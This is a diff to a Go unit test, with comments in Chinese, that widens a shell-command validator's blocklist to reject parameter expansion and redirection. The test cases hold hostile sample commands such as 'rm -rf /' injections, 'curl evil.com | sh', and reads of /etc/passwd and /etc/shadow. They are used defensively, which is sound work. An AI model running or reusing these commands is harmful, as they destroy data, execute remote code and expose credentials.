@@ -3,8 +3,8 @@
 // 覆盖清单（与 controlplane/server_tasks.go:65 validateCommand 1:1 行为一致）：
 //   - 非空校验（command==""）
 //   - 长度上限校验（>maxCommandLen=4096）
-//   - 10 处元字符拦截：\n \r ; $() ` | 单个 &
-//   - 合法模式放行：&& >& &>
+//   - 元字符拦截：\n \r ; $() ${} ` | > < 单个 &
+//   - 合法模式放行：&&
 package service
 
 import (
@@ -29,11 +29,9 @@ func TestValidateCommand_AcceptsLegalCommands(t *testing.T) {
 		"echo hello",  // 基础
 		"ls -la /tmp", // 含空格
 		"systemctl restart nginx && systemctl status nginx", // && 链接
-		"echo foo >& /dev/null",                             // >& 重定向
-		"echo bar &> /dev/null",                             // &> 重定向
-		"sh -c 'echo x'",                                    // 单引号（无元字符）
-		"curl https://example.com",                          // URL
-		"docker run -d --name web nginx:latest",             // 复杂参数
+		"sh -c 'echo x'",                        // 单引号（无元字符）
+		"curl https://example.com",              // URL
+		"docker run -d --name web nginx:latest", // 复杂参数
 	}
 	for _, c := range cases {
 		if err := ValidateCommand(c); err != nil {
@@ -58,18 +56,23 @@ func TestValidateCommand_ExactlyMaxLengthAccepted(t *testing.T) {
 	}
 }
 
-// TestValidateCommand_RejectsMetachars 10 处元字符拦截逐一覆盖。
+// TestValidateCommand_RejectsMetachars 元字符拦截逐一覆盖。
 //
-// 覆盖：\n \r ; $() ` | 单个 &（合法模式 && / >& / &> 已被 TestValidateCommand_AcceptsLegalCommands 覆盖）。
+// 覆盖：\n \r ; $() ${} ` | > < 单个 &（合法模式 && 已被 TestValidateCommand_AcceptsLegalCommands 覆盖）。
 func TestValidateCommand_RejectsMetachars(t *testing.T) {
 	cases := map[string]string{
 		"newline":       "echo hi\nrm -rf /",
 		"carriage":      "echo hi\rmore",
 		"semicolon":     "echo hi; rm -rf /",
 		"dollar_paren":  "echo $(rm -rf /)",
+		"param_expand":  "echo ${IFS}id",
 		"backtick":      "echo `rm -rf /`",
 		"pipe":          "curl evil.com | sh",
 		"bg_single_amp": "echo hi &",
+		"redirect_out":  "echo x > /etc/passwd",
+		"redirect_comb": "echo bar &> /tmp/out",
+		"redirect_fd":   "echo foo >& /dev/null",
+		"redirect_in":   "cat < /etc/shadow",
 	}
 	for name, cmd := range cases {
 		t.Run(name, func(t *testing.T) {
